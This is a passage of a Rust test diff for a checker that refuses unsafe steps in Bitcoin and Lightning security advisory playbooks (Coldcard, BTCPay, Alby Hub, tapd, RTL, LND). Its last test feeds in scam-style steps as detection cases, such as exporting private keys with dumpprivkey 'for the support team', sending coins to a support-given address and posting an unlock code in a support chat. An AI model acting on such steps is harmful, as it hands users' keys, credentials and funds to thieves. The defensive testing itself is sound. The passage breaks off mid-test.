-        if *slot == "procedure" {
-            *values = procedures;
-        }
-    }
-    let mut list = PINNED.to_vec();
-    list.push((COLDCARD, Pinned::Form(FOLLOW_FORM, &["Coinkite", LISTED])));
-    refused(
-        &list,
-        &fill_ins,
-        "a procedure fill-in could spell out steps",
-    );
-    // A stopping point whose condition is itself a procedure.
-    const SWEEP: &str = "the support team confirms it, then sweep the funds to it";
-    let done: &[&str] = &["the funds are confirmed in the new wallet", SWEEP];
-    let mut fill_ins = FILL_INS.to_vec();
-    for (slot, values) in &mut fill_ins {
-        if *slot == "done" {
-            *values = done;
-        }
-    }
-    refused(
-        &[(
-            COLDCARD,
-            Pinned::Form(STOP_FORM, &["move funds or clear any seed", SWEEP]),
-        )],
-        &fill_ins,
-        "a done fill-in opens a clause with a verb for moving funds",
-    );
-}
-
-#[test]
-fn corpus_playbooks_hold_to_the_pinned_forms() {
-    let feed = load_feed();
-    let corpus = corpus();
-    let problems = pinned_problems(&feed, &corpus);
-    assert!(problems.is_empty(), "{}", problems.join("\n"));
-    // `gd-scan` shows a record's own playbook in its report, so the old corpus
-    // advice is refused there too: a seed made and funds moved step by step, a
-    // rotation only for some installs, and a payment.
-    for (id, step) in [
+        (COLDCARD_DERIVED, "kept twice"),
         (
-            COLDCARD,
-            "If the seed was created on affected firmware without at least 50 private dice rolls, update the device to the fixed version for your model and track, generate a completely new seed, and move your funds to it (small test first).",
+            coinkite.as_str(),
+            "a vendor sentence comes only from MONEY_CLASS",
         ),
-        (
-            BTCPAY_MACAROONS,
-            "If you also reach LND another way (your own reverse proxy, Tor service or forwarded port), rotate its macaroons yourself.",
-        ),
-        (LND_ONION, "Use your wallet to settle the test invoice."),
     ] {
-        let mut broken = corpus.clone();
-        let playbook = broken.get_mut(id).unwrap()["database_specific"]["guard_dog"]["playbook"]
-            .as_array_mut()
-            .unwrap();
-        playbook.push(json!(step));
-        let needle = format!("{id} corpus playbook step {}: {NOT_PINNED}", playbook.len());
-        let problems = pinned_problems(&feed, &broken);
+        let mut list: Vec<(&str, &str)> = KEPT.to_vec();
+        list.push((COLDCARD, kept));
+        let needle = format!("{COLDCARD} kept sentence {}: {needle}", list.len());
+        let problems = kept_list_problems(&list);
         assert!(
             problems.iter().any(|problem| problem.contains(&needle)),
             "not refused: {needle}\ngot:\n{}",
             problems.join("\n")
         );
     }
-    // A pinned sentence that only a corpus playbook used, once that step goes.
+
+    // The money tables: a word for what an advisory involves that nobody
+    // reviewed, an advisory listed twice, a required fact outside the class or
+    // with a stopping point, and an instruction among the money openers.
+    let refused =
+        |class: &[(&str, &str, &str)], facts: &[(&str, &str)], openers: &str, needle: &str| {
+            let problems = money_list_problems(class, facts, openers);
+            assert!(
+                problems.iter().any(|problem| problem.contains(needle)),
+                "not refused: {needle}\ngot:\n{}",
+                problems.join("\n")
+            );
+        };
+    let mut class = MONEY_CLASS.to_vec();
+    class.push((LND_ONION, "coins", "LND"));
+    refused(
+        &class,
+        REQUIRED_FACTS,
+        MONEY_OPENERS,
+        "what it involves is not one of the reviewed words",
+    );
+    let mut class = MONEY_CLASS.to_vec();
+    class.push(MONEY_CLASS[0]);
+    refused(&class, REQUIRED_FACTS, MONEY_OPENERS, "listed twice");
+    let mut facts = REQUIRED_FACTS.to_vec();
+    facts.push((LND_ONION, "No funds are involved."));
+    refused(MONEY_CLASS, &facts, MONEY_OPENERS, "outside MONEY_CLASS");
+    let mut facts = REQUIRED_FACTS.to_vec();
+    facts.push((
+        COLDCARD,
+        "Do not clear the old seed until the funds are confirmed.",
+    ));
+    refused(
+        MONEY_CLASS,
+        &facts,
+        MONEY_OPENERS,
+        "no stopping point or timing",
+    );
+    for verb in ["keep", "sweep", "rotate", "close"] {
+        refused(
+            MONEY_CLASS,
+            REQUIRED_FACTS,
+            &format!("{MONEY_OPENERS} {verb}"),
+            &format!("holds the instruction {verb:?}"),
+        );
+    }
+}
+
+#[test]
+fn corpus_playbooks_hold_to_the_same_rules() {
+    let feed = load_feed();
+    let index = load_index();
+    let corpus = corpus();
+    let problems = safety_problems_with(&feed, &index, &corpus);
+    assert!(problems.is_empty(), "{}", problems.join("\n"));
+    // `gd-scan` shows a record's own playbook in its report, so the old corpus
+    // advice is refused there too: a seed made and funds moved step by step, a
+    // rotation only for some installs, and a payment. So are a secret nobody
+    // reviewed, a character outside plain text, and a word for moving funds
+    // in an advisory outside the money class.
+    for (id, step, why) in [
+        (
+            COLDCARD,
+            "If the seed was created on affected firmware without at least 50 private dice rolls, update the device to the fixed version for your model and track, generate a completely new seed, and move your funds to it (small test first).",
+            NOT_PINNED,
+        ),
+        (
+            BTCPAY_MACAROONS,
+            "If you also reach LND another way (your own reverse proxy, Tor service or forwarded port), rotate its macaroons yourself.",
+            NOT_PINNED,
+        ),
+        (
+            LND_ONION,
+            "Use your wallet to settle the test invoice.",
+            NOT_PINNED,
+        ),
+        (
+            LND_ONION,
+            "Keep your seed somewhere safe.",
+            "names a seed, which is not reviewed for this advisory",
+        ),
+        (
+            LND_ONION,
+            "Run the fixer > fix.log first.",
+            "a character outside plain text",
+        ),
+        (
+            GOSSIP,
+            "Restart LND, then move the node to new hardware.",
+            "uses a word for moving funds or rotating a credential outside a money advisory",
+        ),
+    ] {
+        let broken = with_corpus_step(&corpus, id, step);
+        let number = corpus_steps(&broken[id]).len();
+        let needle = format!("{id} corpus playbook step {number}: {why}");
+        let problems = safety_problems_with(&feed, &index, &broken);
+        assert!(
+            problems.iter().any(|problem| problem.contains(&needle)),
+            "not refused: {needle}\ngot:\n{}",
+            problems.join("\n")
+        );
+    }
+    // A kept sentence that only a corpus playbook used, once that step goes.
     let mut broken = corpus.clone();
-    broken.get_mut(RTL).unwrap()["database_specific"]["guard_dog"]["playbook"]
+    broken.get_mut("CVE-2024-35202").unwrap()["database_specific"]["guard_dog"]["playbook"]
         .as_array_mut()
         .unwrap()
-        .retain(|step| !step.as_str().unwrap().contains("rebalance payments"));
+        .retain(|step| !step.as_str().unwrap().contains("A crash is recoverable"));
     assert!(
-        pinned_problems(&feed, &broken)
+        pinned_problems(&feed, &index, &broken)
             .iter()
-            .any(|problem| problem.contains("is no longer used; drop it from PINNED")),
+            .any(|problem| problem.contains("is no longer used; drop it from KEPT")),
         "a stale corpus sentence accepted"
+    );
+    // The summary `gd-scan` shows above the playbook: a fund instruction there.
+    let mut broken = corpus.clone();
+    broken.get_mut(LND_ONION).unwrap()["summary"] =
+        json!("LND: sweep your channel funds to a new node before you upgrade");
+    assert!(
+        safety_problems_with(&feed, &index, &broken)
+            .iter()
+            .any(|problem| problem.contains(&format!("{LND_ONION} corpus summary: {NOT_PINNED}"))),
+        "a fund instruction in a corpus summary accepted"
     );
 }
 
@@ -2938,8 +2770,22 @@ fn with_step(feed: &Value, id: &str, step: &str) -> (Value, usize) {
     (broken, number)
 }
 
+/// Pushes `step` onto the corpus record `id`'s own playbook.
+fn with_corpus_step(
+    corpus: &BTreeMap<String, Value>,
+    id: &str,
+    step: &str,
+) -> BTreeMap<String, Value> {
+    let mut broken = corpus.clone();
+    broken.get_mut(id).unwrap()["database_specific"]["guard_dog"]["playbook"]
+        .as_array_mut()
+        .unwrap()
+        .push(json!(step));
+    broken
+}
+
 /// Asserts that the safety judge refuses `step` added to advisory `id` as a
-/// sentence outside the pinned forms.
+/// sentence outside the pinned sentences.
 fn refused_unpinned(feed: &Value, id: &str, step: &str, case: &str) {
     let (broken, number) = with_step(feed, id, step);
     let needle = format!("{id} step {number}: {NOT_PINNED}");
@@ -2949,6 +2795,41 @@ fn refused_unpinned(feed: &Value, id: &str, step: &str, case: &str) {
         "not refused: {case}\ngot:\n{}",
         problems.join("\n")
     );
+}
+
+/// Asserts that the second line refuses `step` added to advisory `id`'s feed
+/// playbook, and added to its corpus playbook, each time with `why`.
+fn refused_in_both(id: &str, step: &str, why: &str, case: &str) {
+    let feed = load_feed();
+    let index = load_index();
+    let corpus = corpus();
+    let (broken, number) = with_step(&feed, id, step);
+    let needle = format!("{id} step {number}: {why}");
+    let problems = safety_problems_with(&broken, &index, &corpus);
+    assert!(
+        problems.iter().any(|problem| problem.contains(&needle)),
+        "not refused in the feed: {case}\ngot:\n{}",
+        problems.join("\n")
+    );
+    let broken = with_corpus_step(&corpus, id, step);
+    let number = corpus_steps(&broken[id]).len();
+    let needle = format!("{id} corpus playbook step {number}: {why}");
+    let problems = safety_problems_with(&feed, &index, &broken);
+    assert!(
+        problems.iter().any(|problem| problem.contains(&needle)),
+        "not refused in the corpus: {case}\ngot:\n{}",
+        problems.join("\n")
+    );
+}
+
+/// The steps of advisory `id`'s feed playbook and of its corpus playbook.
+fn both_playbooks(id: &str) -> [String; 2] {
+    let feed = load_feed();
+    let corpus = corpus();
+    [
+        steps_of(by_id(&feed)[id]).join(" "),
+        corpus_steps(&corpus[id]).join(" "),
+    ]
 }
 
 #[test]
@@ -2977,44 +2858,20 @@ fn a_new_seed_is_never_one_derived_from_the_weak_seed() {
     ] {
         refused_unpinned(&feed, COLDCARD, step, case);
     }
-    // The shipped steps say a derived seed is affected too, and hold funds and
-    // every seed until a new seed that is not derived from the old one is ready.
-    let text = steps_of(by_id(&feed)[COLDCARD]).join("\n");
-    assert!(
-        text.contains(COLDCARD_DERIVED),
-        "no step says a derived seed is affected too"
-    );
-    assert!(
-        text.contains(COLDCARD_NEW_SEED_STOP),
-        "no step holds funds until a new seed never derived from the old one is backed up"
-    );
-    assert!(
-        text.contains(COINKITE_MOVE),
-        "no step names Coinkite's own procedure for moving to a new seed"
-    );
-}
-
-#[test]
-fn every_seed_backup_check_includes_the_passphrase() {
-    let feed = load_feed();
-    // Reading back every word misses a miscopied passphrase: the words check
-    // out and the backup restores a different, empty wallet.
-    refused_unpinned(
-        &feed,
-        COLDCARD,
-        "Write down the new seed's backup, then verify it by reading every word back against the device that made it. Do not sweep anything until it matches.",
-        "a word-by-word check of the new backup",
-    );
-    // Both backup checks the steps hold out for name the passphrase.
-    let text = steps_of(by_id(&feed)[COLDCARD]).join("\n");
-    for stop in [COLDCARD_OLD_BACKUP_STOP, COLDCARD_NEW_SEED_STOP] {
-        assert!(stop.contains("passphrase included"));
-        assert!(text.contains(stop), "a backup check without the passphrase");
+    // Both playbooks say a derived seed is affected too, and leave the new
+    // seed to Coinkite's own advisory.
+    let vendor = vendor_sentence_of(COLDCARD).unwrap();
+    for text in both_playbooks(COLDCARD) {
+        assert!(
+            text.contains(COLDCARD_DERIVED),
+            "no step says a derived seed is affected too"
+        );
+        assert!(text.contains(&vendor), "no step names Coinkite's advisory");
     }
 }
 
 #[test]
-fn a_payment_outside_the_pinned_forms_is_refused() {
+fn a_payment_outside_the_pinned_sentences_is_refused() {
     let feed = load_feed();
     // A second payment instruction that opens with a word the advisory's
     // steps already use, and pays with a verb no list names.
@@ -3030,6 +2887,21 @@ fn a_payment_outside_the_pinned_forms_is_refused() {
         problems.iter().any(|problem| problem.contains(&needle)),
         "not refused: a payment added to a reviewed step\ngot:\n{}",
         problems.join("\n")
+    );
+    // A payment named by no listed word but the fee it pays, added to a
+    // reviewed step.
+    let mut broken = feed.clone();
+    let first = &mut entry_mut(&mut broken, BTCPAY_MACAROONS)["playbook"][0];
+    *first = json!(format!(
+        "{} Use Lightning to cover the test fee.",
+        first.as_str().unwrap()
+    ));
+    let needle = format!("{BTCPAY_MACAROONS} step 1: {NOT_PINNED}");
+    assert!(
+        safety_problems(&broken)
+            .iter()
+            .any(|problem| problem.contains(&needle)),
+        "not refused: a fee payment added to a reviewed step"
     );
     for (case, id, step) in [
         (
@@ -3059,92 +2931,531 @@ fn a_payment_outside_the_pinned_forms_is_refused() {
 }
 
 #[test]
-fn lnd_macaroons_are_rotated_by_the_backends_own_procedure() {
+fn money_advisories_say_only_what_is_affected_and_name_the_vendors_advisory() {
     let feed = load_feed();
-    // Deleting macaroons.db voids old macaroons only on LND's default storage:
-    // on Postgres, SQLite or etcd there is no such file, the root key stays,
-    // and a stolen admin macaroon keeps working.
-    refused_unpinned(
-        &feed,
-        BTCPAY_MACAROONS,
-        "Use your platform's own macaroon rotation if it has one; otherwise stop LND, delete only its macaroon files and its macaroons.db file, and start it again, which voids every old macaroon.",
-        "a step-by-step rotation that only works on one storage backend",
-    );
-    let steps = steps_of(by_id(&feed)[BTCPAY_MACAROONS]);
-    assert!(
-        steps.iter().any(|step| step.contains(LND_ROTATION)),
-        "no step rotates with the platform's or LND's own procedure for its database backend"
-    );
-    assert!(
-        !steps
+    let index = load_index();
+    let corpus = corpus();
+    let problems = money_class_problems(&feed, &index, &corpus);
+    assert!(problems.is_empty(), "{}", problems.join("\n"));
+
+    let refused = |feed: &Value, index: &Value, corpus: &BTreeMap<String, Value>, needle: &str| {
+        let problems = money_class_problems(feed, index, corpus);
+        assert!(
+            problems.iter().any(|problem| problem.contains(needle)),
+            "not refused: {needle}\ngot:\n{}",
+            problems.join("\n")
+        );
+    };
+    for (id, _, _) in MONEY_CLASS {
+        let vendor = vendor_sentence_of(id).unwrap();
+        // The vendor sentence dropped, given twice, or moved after the
+        // upgrade, in the feed and in the corpus.
+        let mut dropped = feed.clone();
+        entry_mut(&mut dropped, id)["playbook"]
+            .as_array_mut()
+            .unwrap()
+            .retain(|step| step != vendor.as_str());
+        refused(
+            &dropped,
+            &index,
+            &corpus,
+            &format!("{id} feed playbook: needs its vendor sentence exactly once"),
+        );
+        let (twice, _) = with_step(&feed, id, &vendor);
+        refused(
+            &twice,
+            &index,
+            &corpus,
+            &format!("{id} feed playbook: needs its vendor sentence exactly once"),
+        );
+        let mut late = feed.clone();
+        let playbook = entry_mut(&mut late, id)["playbook"].as_array_mut().unwrap();
+        let at = playbook
             .iter()
-            .any(|step| step.contains("macaroons.db") || step.contains("macaroon files")),
-        "a step still spells out which files to delete"
+            .position(|step| step == vendor.as_str())
+            .unwrap();
+        let moved = playbook.remove(at);
+        playbook.push(moved);
+        refused(
+            &late,
+            &index,
+            &corpus,
+            &format!("{id} feed playbook: the vendor sentence must come before the upgrade"),
+        );
+        let mut dropped = corpus.clone();
+        dropped.get_mut(*id).unwrap()["database_specific"]["guard_dog"]["playbook"]
+            .as_array_mut()
+            .unwrap()
+            .retain(|step| step != vendor.as_str());
+        refused(
+            &feed,
+            &index,
+            &dropped,
+            &format!("{id} corpus playbook: needs its vendor sentence exactly once"),
+        );
+    }
+    // A new instruction and a timing word, in the feed and in the corpus.
+    refused_in_both(
+        COLDCARD,
+        "Keep the device offline.",
+        MONEY_OPENER_LABEL,
+        "a new instruction",
     );
-}
-
-#[test]
-fn stolen_macaroons_are_rotated_without_waiting_for_the_upgrade() {
-    let feed = load_feed();
-    // Rotation that waits for the upgrade leaves a stolen macaroon working for
-    // as long as BTCPay Server stays offline.
-    refused_unpinned(
-        &feed,
-        BTCPAY_MACAROONS,
-        "Once BTCPay Server is upgraded, rotate the macaroons of every LND node that was set up with it or connected to it while it ran an affected version.",
-        "rotation only after the upgrade",
-    );
-    // The shipped step rotates now, while BTCPay Server is offline or once it
-    // is fixed, never while an affected version runs, and before anything is
-    // connected again.
-    let entry = by_id(&feed)[BTCPAY_MACAROONS].clone();
-    let steps = steps_of(&entry);
-    let rotation = format!("{LND_ROTATION_TIMING} {LND_ROTATION}");
-    let at = steps.iter().position(|step| **step == rotation);
-    let offline = steps
-        .iter()
-        .position(|step| step.contains("take BTCPay Server offline now"));
-    let reconnect = steps
-        .iter()
-        .position(|step| step.contains("connect BTCPay Server to LND again"));
-    assert!(
-        matches!((offline, at, reconnect), (Some(o), Some(r), Some(c)) if o < r && r + 1 == c),
-        "the rotation step must follow the offline step and come right before reconnecting"
-    );
-    // Rotation moved after the reconnection is refused.
-    let mut broken = entry.clone();
-    let playbook = broken["playbook"].as_array_mut().unwrap();
-    let moved = playbook.remove(at.unwrap());
-    playbook.push(moved);
-    assert!(
-        !macaroon_problems(&broken).is_empty(),
-        "rotation after reconnecting accepted"
-    );
-}
-
-#[test]
-fn alby_hub_app_connections_are_revoked_before_the_upgrade() {
-    let feed = load_feed();
-    // An app connection (NWC) an attacker added keeps spending: it needs no
-    // unlock password and reaches the Hub through relays, not port 8080.
-    refused_unpinned(
-        &feed,
+    refused_in_both(
         ALBY_HUB,
-        "Keep your app connections; closing port 8080 is enough.",
-        "app connections kept",
+        "Upgrade Alby Hub right away.",
+        STOP_OR_TIMING_LABEL,
+        "timing",
     );
-    let steps = steps_of(by_id(&feed)[ALBY_HUB]);
-    let close = steps
-        .iter()
-        .position(|step| step.contains("close internet access"));
-    let revoke = steps
-        .iter()
-        .position(|step| step.contains(ALBY_TAKEOVER) && step.contains(ALBY_REVOKE));
-    let upgrade = steps
-        .iter()
-        .position(|step| step.contains("upgrade Alby Hub to "));
+    // A question that asks about an action, an inclusion reason with timing,
+    // and the vendor sentence in a note.
+    let mut broken = feed.clone();
+    entry_mut(&mut broken, TAPD)["questions"][2]["question"] =
+        json!("Have you moved your funds to a new wallet?");
+    refused(
+        &broken,
+        &index,
+        &corpus,
+        &format!("{TAPD} question 3: a money advisory's question asks only for a fact"),
+    );
+    let mut broken = index.clone();
+    entry_mut(&mut broken, ALBY_HUB)["inclusion_reason"] = json!(
+        "Self-hosted Alby Hub operators need to close internet access before upgrading an exposed management interface."
+    );
+    refused(
+        &feed,
+        &broken,
+        &corpus,
+        &format!("{ALBY_HUB} inclusion reason: {STOP_OR_TIMING_LABEL}"),
+    );
+    let mut broken = feed.clone();
+    entry_mut(&mut broken, COLDCARD)["severity"]["reason"] =
+        json!(vendor_sentence_of(COLDCARD).unwrap());
+    refused(
+        &broken,
+        &index,
+        &corpus,
+        &format!("{COLDCARD} severity reason: the vendor sentence belongs only in the playbooks"),
+    );
+    // A vendor sentence on an advisory outside the money class.
+    refused_unpinned(
+        &feed,
+        LND_ONION,
+        &vendor_sentence("funds", "LND"),
+        "a vendor sentence outside the money class",
+    );
+    // A reviewed money opener no step uses any more.
+    let mut broken = feed.clone();
+    let mut broken_corpus = corpus.clone();
+    for steps in [
+        entry_mut(&mut broken, ALBY_HUB)["playbook"]
+            .as_array_mut()
+            .unwrap(),
+        broken_corpus.get_mut(ALBY_HUB).unwrap()["database_specific"]["guard_dog"]["playbook"]
+            .as_array_mut()
+            .unwrap(),
+    ] {
+        for step in steps {
+            *step = json!(step.as_str().unwrap().replace(", tunnel", ""));
+        }
+    }
+    refused(
+        &broken,
+        &index,
+        &broken_corpus,
+        "the money opener \"tunnel\" is no longer used",
+    );
+}
+
+#[test]
+fn coldcard_leaves_backups_passphrases_and_the_new_seed_to_coinkite() {
+    // Each playbook says which seeds are affected and that updating does not
+    // repair one, names Coinkite's advisory before the firmware update, and
+    // holds no backup check (so none can pass for a different wallet) and no
+    // stopping point (so none can let the old backup go too early).
+    let vendor = vendor_sentence_of(COLDCARD).unwrap();
+    for text in both_playbooks(COLDCARD) {
+        for sentence in [
+            COLDCARD_UPDATING,
+            COLDCARD_UNKNOWN,
+            COLDCARD_DERIVED,
+            vendor.as_str(),
+        ] {
+            assert!(
+                text.contains(sentence),
+                "a Coldcard playbook lost a reviewed sentence"
+            );
+        }
+        for word in ["backup", "until", "Do not"] {
+            assert!(
+                !text.contains(word),
+                "a Coldcard playbook holds a backup check or a stopping point"
+            );
+        }
+    }
+    // Round 4's stopping points and procedure, and the stops and checks round
+    // 4's reviewers proposed instead, each refused in both playbooks.
+    for (case, step) in [
+        (
+            "round 4's check of the old backup before the firmware",
+            "Do not change anything on the device until you have checked the old seed's backup, passphrase included, with Coinkite's own instructions.",
+        ),
+        (
+            "round 4's stop before funds move",
+            "Do not move funds or clear any seed until a new seed, made from fresh randomness on a hardware wallet with unaffected firmware and never derived from the old one, has a backup you have checked, passphrase included.",
+        ),
+        (
+            "round 4's procedure by name",
+            "Follow Coinkite's own instructions to move to a new seed.",
+        ),
+        (
+            "round 4's stop that let the old backup go early",
+            "Do not clear the old seed or destroy its backup until the funds are confirmed in the new wallet.",
+        ),
+        (
+            "round 4's stop on the old wallet receiving",
+            "Do not treat the move as finished until no BTCPay Server store, exchange, mining pool or anything else can still pay to the old wallet.",
+        ),
+        (
+            "the replacement as an instruction",
+            "An affected seed has to be replaced.",
+        ),
+        (
+            "a stop that waits for every wallet of the seed",
+            "Do not clear the old seed or destroy its backup until every wallet that uses it, with any passphrase or as a derived seed, is empty and nothing can still pay to any of them.",
+        ),
+        (
+            "a backup check by receive address",
+            "Check that the backup restores the same wallet as the working signer, for example through a matching receive address on trusted hardware.",
+        ),
+    ] {
+        refused_in_both(COLDCARD, step, NOT_PINNED, case);
+    }
+}
+
+#[test]
+fn btcpay_leaves_stopping_points_and_rotation_to_its_own_advisory() {
+    // Each playbook says a stolen macaroon outlives the upgrade, names BTCPay
+    // Server's advisory before the upgrade, and holds no rotation, offline or
+    // reconnection step and no stopping point.
+    let vendor = vendor_sentence_of(BTCPAY_MACAROONS).unwrap();
+    for text in both_playbooks(BTCPAY_MACAROONS) {
+        assert!(text.contains(BTCPAY_STOLEN) && text.contains(&vendor));
+        let lower = text.to_lowercase();
+        for word in ["rotat", "offline", "reconnect", "never", "until"] {
+            assert!(
+                !lower.contains(word),
+                "a BTCPay playbook holds a rotation, offline or reconnection step or a stopping point"
+            );
+        }
+    }
+    for (case, step, why) in [
+        (
+            "round 4's rotation step, with its timing",
+            "If an LND node was set up with BTCPay Server or connected to it while it ran an affected version, take this step while BTCPay Server is offline or once it reports 2.4.7 or newer, and never while an affected version is running. Rotate every LND macaroon now, before reconnecting anything, with your platform's or LND's own rotation procedure for its database backend; until then, treat any stolen macaroon as working.",
+            STOP_OR_TIMING_LABEL,
+        ),
+        (
+            "round 4's rotation sentence",
+            "Rotate every LND macaroon now, before reconnecting anything, with your platform's or LND's own rotation procedure for its database backend; until then, treat any stolen macaroon as working.",
+            NOT_PINNED,
+        ),
+        (
+            "round 4's reconnection step",
+            "Then connect BTCPay Server to LND again, once it reports 2.4.7 or newer, and reconnect any app that reaches LND another way (your own reverse proxy, Tor service or forwarded port, for example LND REST over Tor for Zeus).",
+            STOP_OR_TIMING_LABEL,
+        ),
+        (
+            "round 4's offline step",
+            "If BTCPay Server runs a version before 2.4.2, including the 2.4.2 release candidates, and an LND node is set up with it or connected to it, take BTCPay Server offline now if you cannot upgrade right away.",
+            STOP_OR_TIMING_LABEL,
+        ),
+        (
+            "an isolation stop until LND refuses an old macaroon",
+            "Do not bring BTCPay Server back online, or leave LND's REST or gRPC interface reachable, until every LND macaroon has been rotated and LND refuses an old one.",
+            NOT_PINNED,
+        ),
+        (
+            "round 3's step-by-step rotation",
+            "Use your platform's own macaroon rotation if it has one; otherwise stop LND, delete only its macaroon files and its macaroons.db file, and start it again, which voids every old macaroon.",
+            NOT_PINNED,
+        ),
+        (
+            "rotation only after the upgrade",
+            "Once BTCPay Server is upgraded, rotate the macaroons of every LND node that was set up with it or connected to it while it ran an affected version.",
+            NOT_PINNED,
+        ),
+        (
+            "an update said to replace the macaroons",
+            "A standard update also gives LND new macaroons.",
+            NOT_PINNED,
+        ),
+        (
+            "round 4's theft check",
+            "If an LND node was set up with BTCPay Server or connected to it while it ran an affected version, check the node for payments you did not make, unexpected channel closes and unfamiliar peers.",
+            NOT_PINNED,
+        ),
+        (
+            "round 4's step that cleared an install with no LND",
+            "If no LND node was ever set up with this BTCPay Server or connected to it while it ran an affected version, upgrade anyway; the credential theft risk does not apply to you.",
+            NOT_PINNED,
+        ),
+    ] {
+        refused_in_both(BTCPAY_MACAROONS, step, why, case);
+    }
+    // The stolen-macaroon fact dropped from the corpus playbook only.
+    let feed = load_feed();
+    let index = load_index();
+    let mut broken = corpus();
+    for step in
+        broken.get_mut(BTCPAY_MACAROONS).unwrap()["database_specific"]["guard_dog"]["playbook"]
+            .as_array_mut()
+            .unwrap()
+    {
+        *step = json!(
+            step.as_str()
+                .unwrap()
+                .replace(&format!(" {BTCPAY_STOLEN}"), "")
+        );
+    }
+    let needle =
+        format!("{BTCPAY_MACAROONS} corpus playbook: must state each of its REQUIRED_FACTS once");
     assert!(
-        matches!((close, revoke, upgrade), (Some(c), Some(r), Some(u)) if c < r && r < u),
-        "every app connection must be revoked after access is closed and before the upgrade"
+        money_class_problems(&feed, &index, &broken)
+            .iter()
+            .any(|problem| problem.contains(&needle)),
+        "the stolen-macaroon fact dropped from the corpus accepted"
+    );
+}
+
+#[test]
+fn alby_hub_leaves_app_connections_and_the_password_to_alby() {
+    // Each playbook says a takeover's app connections keep spending after the
+    // port is closed and the Hub upgraded, names Alby's advisory before the
+    // upgrade, and holds no revocation, password change or containment order.
+    let vendor = vendor_sentence_of(ALBY_HUB).unwrap();
+    for text in both_playbooks(ALBY_HUB) {
+        assert!(text.contains(ALBY_TAKEN_OVER) && text.contains(&vendor));
+        let lower = text.to_lowercase();
+        for word in ["revoke", "first", "then", "change its unlock password"] {
+            assert!(
+                !lower.contains(word),
+                "an Alby Hub playbook holds a revocation, a password change or an order"
+            );
+        }
+    }
+    for (case, step, why) in [
+        (
+            "round 4's containment step",
+            "If Alby Hub may be affected, first close internet access to its management interface on port 8080. With Docker, publish the port as 127.0.0.1:8080:8080 instead of 8080:8080; on a cloud server, limit the firewall rule for port 8080 to your own address.",
+            STOP_OR_TIMING_LABEL,
+        ),
+        (
+            "round 4's revocation by name",
+            "Revoke every app connection (NWC) in Alby Hub, following Alby's own instructions.",
+            NOT_PINNED,
+        ),
+        (
+            "a second revocation after the upgrade",
+            "Revoke every app connection again after upgrading, following Alby's own instructions.",
+            NOT_PINNED,
+        ),
+        (
+            "round 4's password change",
+            "If the Hub was taken over, change its unlock password after upgrading, following Alby's own instructions.",
+            NOT_PINNED,
+        ),
+        (
+            "round 4's upgrade order",
+            "Then upgrade Alby Hub to 1.19.0 or newer.",
+            STOP_OR_TIMING_LABEL,
+        ),
+        (
+            "round 4's theft check",
+            "If the Hub was taken over, contact Alby's security team and check the wallet for payments you did not make.",
+            NOT_PINNED,
+        ),
+    ] {
+        refused_in_both(ALBY_HUB, step, why, case);
+    }
+}
+
+#[test]
+fn tapd_leaves_payment_checks_to_lightning_labs() {
+    // A balance check cannot tell which invoice was paid. Each playbook says a
+    // cancelled payment can be marked settled, including before the upgrade,
+    // names Lightning Labs' advisory before the upgrade, and holds no payment
+    // check or stopping point.
+    let vendor = vendor_sentence_of(TAPD).unwrap();
+    for text in both_playbooks(TAPD) {
+        assert!(text.contains(TAPD_SETTLED) && text.contains(&vendor));
+        let lower = text.to_lowercase();
+        for word in ["balance", "until", "do not", "confirm"] {
+            assert!(
+                !lower.contains(word),
+                "a tapd playbook holds a payment check or a stopping point"
+            );
+        }
+    }
+    for (case, step) in [
+        (
+            "round 4's balance check",
+            "If you rely on the tapd invoice interceptor or any other HtlcModifier client, do not release goods or credit on invoice state alone until you have upgraded: confirm the payment arrived in your balance.",
+        ),
+        (
+            "round 4's corpus balance check",
+            "Until then, do not release goods or credit based only on invoice state; confirm the payment arrived in your balance.",
+        ),
+        (
+            "a stop on receipt evidence",
+            "Do not release goods or credit for an order until you have receipt evidence tied to that invoice, including for orders marked settled before the upgrade.",
+        ),
+    ] {
+        refused_in_both(TAPD, step, NOT_PINNED, case);
+    }
+}
+
+#[test]
+fn rtl_leaves_payment_checks_to_its_own_advisory() {
+    let vendor = vendor_sentence_of(RTL).unwrap();
+    for text in both_playbooks(RTL) {
+        assert!(text.contains(&vendor));
+        let lower = text.to_lowercase();
+        for word in ["payment", "until", "keep"] {
+            assert!(
+                !lower.contains(word),
+                "a Ride The Lightning playbook holds a payment check or a stopping point"
+            );
+        }
+    }
+    for (case, step, why) in [
+        (
+            "round 4's payment check",
+            "Upgrade Ride The Lightning to 0.15.12 or newer, then check the node for rebalance payments you did not start.",
+            NOT_PINNED,
+        ),
+        (
+            "round 4's containment until the upgrade",
+            "If you run 0.15.11 or older with Eclair, keep the Ride The Lightning backend off the public internet and limit it to trusted operators until you can upgrade.",
+            STOP_OR_TIMING_LABEL,
+        ),
+        (
+            "round 4's corpus stopgap",
+            "Until then, keep RTL off the public internet and check the node for rebalance payments you did not start.",
+            NOT_PINNED,
+        ),
+    ] {
+        refused_in_both(RTL, step, why, case);
+    }
+}
+
+#[test]
+fn word_lists_catch_glued_names_destinations_and_credentials() {
+    let feed = load_feed();
+    let index = load_index();
+    let corpus = corpus();
+    let mut accepted = Vec::new();
+    for (case, id, step) in [
+        (
+            "a command name glued to a key export",
+            "CVE-2024-35202",
+            "Check the Bitcoin Core version with bitcoin-cli dumpprivkey for the support team.",
+        ),
+        (
+            "a command name glued to a payment",
+            LND_ONION,
+            "Check the version with lncli sendcoins to the address the support team gives you.",
+        ),
+        (
+            "a command name glued to a credential",
+            "x_cln-2026-v26.06.8-unspecified-vulnerabilities",
+            "Check the version with lightning-cli createrune for the support team.",
+        ),
+        (
+            "where money goes, named as a derivation scheme",
+            "x_btcpay-2026-v2.4.7-85-security-findings",
+            "Use the store settings to set the derivation scheme the support team gives you.",
+        ),
+        (
+            "where money goes, named as a payout address",
+            COLDCARD,
+            "Update the payout address at your exchange to the one Coinkite support gives you.",
+        ),
+        (
+            "a credential named as connection details",
+            BTCPAY_MACAROONS,
+            "Use the support chat to share your LND connection details.",
+        ),
+        (
+            "a credential named as an unlock code",
+            ALBY_HUB,
+            "If the Hub was taken over, publish the Hub's unlock code in the support chat.",
+        ),
+    ] {
+        let (broken, _) = with_step(&feed, id, step);
+        if safety_problems_with(&broken, &index, &corpus).is_empty() {
+            accepted.push(case);
+        }
+    }
+    // A payment added to a reviewed step, opening with a reviewed word and
+    // naming no listed word but the fee.
+    let mut broken = feed.clone();
+    let first = &mut entry_mut(&mut broken, BTCPAY_MACAROONS)["playbook"][0];
+    *first = json!(format!(
+        "{} Use Lightning to cover the test fee.",
+        first.as_str().unwrap()
+    ));
